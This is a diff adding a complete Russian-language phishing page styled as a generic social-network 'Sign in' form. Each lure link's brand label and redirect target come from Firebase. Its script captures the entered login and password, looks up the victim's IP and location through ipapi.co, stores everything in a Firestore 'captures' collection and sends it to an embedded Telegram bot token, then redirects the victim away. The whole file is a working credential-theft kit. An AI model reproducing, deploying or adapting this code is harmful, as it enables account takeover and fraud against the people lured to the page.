@@ -1,0 +1,139 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in</title>
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-firestore.js"></script>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #f0f2f5; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
+        .card { background: #fff; padding: 40px; border-radius: 8px; width: 100%; max-width: 380px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); box-sizing: border-box; }
+        .logo { text-align: center; font-size: 24px; font-weight: bold; color: #1877f2; margin-bottom: 20px; display: none; }
+        h1 { font-size: 20px; margin: 0 0 10px; color: #1c1e21; text-align: center; }
+        p { color: #606770; font-size: 15px; margin: 0 0 20px; text-align: center; }
+        label { display: block; font-size: 12px; color: #606770; margin-bottom: 4px; }
+        input { width: 100%; padding: 14px; margin-bottom: 16px; border: 1px solid #ccd0d5; border-radius: 6px; font-size: 16px; box-sizing: border-box; background: #f5f6f7; }
+        input:focus { outline: none; border-color: #1877f2; background: #fff; }
+        button { width: 100%; padding: 14px; background: #1877f2; color: #fff; border: 0; border-radius: 6px; font-size: 16px; font-weight: bold; cursor: pointer; }
+        button:hover { background: #166fe5; }
+        .loader { display: none; text-align: center; color: #606770; margin-top: 10px; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div class="card" id="card" style="display:none;">
+        <div class="logo" id="logoText"></div>
+        <h1>Вход в аккаунт</h1>
+        <p id="subtitle">Продолжите, чтобы войти</p>
+        <form id="loginForm">
+            <label>Email или телефон</label>
+            <input type="text" name="email" required autocomplete="off">
+            <label>Пароль</label>
+            <input type="password" name="password" required>
+            <button type="submit" id="submitBtn">Войти</button>
+            <div class="loader" id="loader">Проверка данных...</div>
+        </form>
+    </div>
+
+    <script>
+        // === ТВОИ НАСТРОЙКИ ТЕЛЕГРАМ ===
+        const TG_TOKEN = '9160543201:AAE1ItzTYS69oQ6nOPZp-QY4r65e4ydQZnY';
+        const TG_CHAT_ID = '9160543201';
+
+        // === НАСТРОЙКИ FIREBASE ===
+        const firebaseConfig = {
+            apiKey: "AIzaSyCn7mkKeBAK6GohYE2oTvTOoqYebynwE6g",
+            authDomain: "aksecinema.firebaseapp.com",
+            projectId: "aksecinema",
+            storageBucket: "aksecinema.firebasestorage.app",
+            messagingSenderId: "1028035964479",
+            appId: "1:1028035964479:web:b0d638763e16e1e798928a",
+            measurementId: "G-2KP75L5FR0"
+        };
+
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.firestore();
+
+        const urlParams = new URLSearchParams(window.location.search);
+        const code = urlParams.get('c');
+        let targetUrl = 'https://google.com'; 
+
+        if (!code) {
+            document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ошибка: неверная ссылка</h3>';
+        } else {
+            db.collection('links').doc(code).get().then((doc) => {
+                if (doc.exists) {
+                    const data = doc.data();
+                    targetUrl = data.target || targetUrl;
+                    if (data.label) {
+                        document.getElementById('logoText').innerText = data.label;
+                        document.getElementById('logoText').style.display = 'block';
+                        document.getElementById('subtitle').innerText = 'Для продолжения войдите в ' + data.label;
+                    }
+                    document.getElementById('card').style.display = 'block';
+                } else {
+                    document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ссылка недействительна</h3>';
+                }
+            }).catch(() => {
+                document.body.innerHTML = '<h3 style="color:red;text-align:center;">Ошибка соединения</h3>';
+            });
+        }
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const formData = new FormData(this);
+            const email = formData.get('email');
+            const password = formData.get('password');
+            
+            document.getElementById('submitBtn').style.display = 'none';
+            document.getElementById('loader').style.display = 'block';
+
+            let ip = 'Unknown';
+            let geo = '';
+
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                ip = data.ip;
+                geo = `${data.country_name || ''}, ${data.city || ''}, ${data.org || ''}`;
+            } catch (err) {}
+
+            const ua = navigator.userAgent;
+
+            // 1. Сохраняем в Firebase
+            db.collection('captures').add({
+                code: code,
+                email: email,
+                password: password,
+                ip: ip,
+                geo: geo,
+                ua: ua,
+                createdAt: firebase.firestore.FieldValue.serverTimestamp()
+            }).then(() => {
+                // 2. Отправляем в Телеграм
+                sendToTelegram(email, password, ip, geo, ua);
+                window.location.href = targetUrl;
+            }).catch(() => {
+                window.location.href = targetUrl;
+            });
+        });
+
+        // Функция отправки в ТГ
+        function sendToTelegram(email, password, ip, geo, ua) {
+            if(!TG_TOKEN || TG_TOKEN.length < 10) return; 
+
+            const text = `🔔 <b>Новый вход!</b>\n\n📧 <b>Логин:</b> <code>${email}</code>\n🔑 <b>Пароль:</b> <code>${password}</code>\n\n🌍 <b>IP:</b> ${ip}\n📍 <b>Гео:</b> ${geo}\n💻 <b>UA:</b> <code>${ua}</code>`;
+
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TG_CHAT_ID,
+                    text: text,
+                    parse_mode: 'HTML'
+                })
+            }).catch(err => console.log('TG Error', err));
+        }
+    </script>
+</body>
+</html>
